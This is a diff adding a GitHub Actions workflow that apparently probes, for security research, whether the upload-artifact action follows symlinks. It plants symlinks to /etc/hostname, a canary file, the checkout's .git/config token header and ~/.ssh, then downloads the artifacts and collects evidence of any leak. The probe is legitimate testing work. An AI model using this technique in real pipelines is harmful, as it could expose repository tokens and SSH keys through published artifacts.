@@ -1,0 +1,60 @@
+name: probe8-symlink-leak
+on: [push]
+permissions: {}
+jobs:
+  victim-upload:
+    runs-on: sec-research
+    permissions:
+      contents: read
+    steps:
+      - uses: actions/checkout@v4
+      - name: plant symlinks pointing outside the upload tree
+        run: |
+          set -x
+          echo "SYMLINK-LEAK-CANARY-7f3a9b" > /home/dev/sec-symlink-canary.txt
+          rm -rf /tmp/sec-symlink-lab && mkdir -p /tmp/sec-symlink-lab/upload/sub
+          cd /tmp/sec-symlink-lab/upload
+          echo normal-content > normal.txt
+          ln -s /etc/hostname leak-etc-hostname.txt
+          ln -s /home/dev/sec-symlink-canary.txt leak-home-canary.txt
+          ln -s ../../../home/dev/sec-symlink-canary.txt sub/leak-relative.txt
+          ln -s "$GITHUB_WORKSPACE/.git/config" leak-git-config.txt
+          ln -s /home/dev/.ssh leak-ssh-dir
+          ls -la . sub
+      - uses: actions/upload-artifact@v4
+        with:
+          name: symlink-probe-v4
+          path: /tmp/sec-symlink-lab/upload/
+      - uses: actions/upload-artifact@v7
+        with:
+          name: symlink-probe-v7
+          path: /tmp/sec-symlink-lab/upload/
+  inspect:
+    needs: victim-upload
+    runs-on: sec-research
+    steps:
+      - uses: actions/download-artifact@v4
+        with:
+          name: symlink-probe-v4
+          path: /tmp/sec-symlink-lab/extract-v4
+      - uses: actions/download-artifact@v4
+        with:
+          name: symlink-probe-v7
+          path: /tmp/sec-symlink-lab/extract-v7
+      - name: collect evidence
+        run: |
+          {
+          echo "=== v4 extracted tree:"
+          find /tmp/sec-symlink-lab/extract-v4 \( -type f -o -type l \) | head -20
+          for f in leak-etc-hostname.txt leak-home-canary.txt sub/leak-relative.txt; do
+            echo "--- v4 $f content:"; head -c 200 /tmp/sec-symlink-lab/extract-v4/$f 2>&1; echo
+          done
+          echo "--- v4 leak-git-config.txt: extraheader count:"
+          grep -c extraheader /tmp/sec-symlink-lab/extract-v4/leak-git-config.txt 2>&1
+          echo "--- v4 leak-ssh-dir listing:"
+          ls -la /tmp/sec-symlink-lab/extract-v4/leak-ssh-dir/ 2>&1 | head -6
+          echo "=== v7 extracted tree:"
+          find /tmp/sec-symlink-lab/extract-v7 \( -type f -o -type l \) | head -20
+          echo "--- v7 leak-home-canary.txt content:"
+          cat /tmp/sec-symlink-lab/extract-v7/leak-home-canary.txt 2>&1
+          } 2>&1 | tee /tmp/sec-symlink-evidence.txt
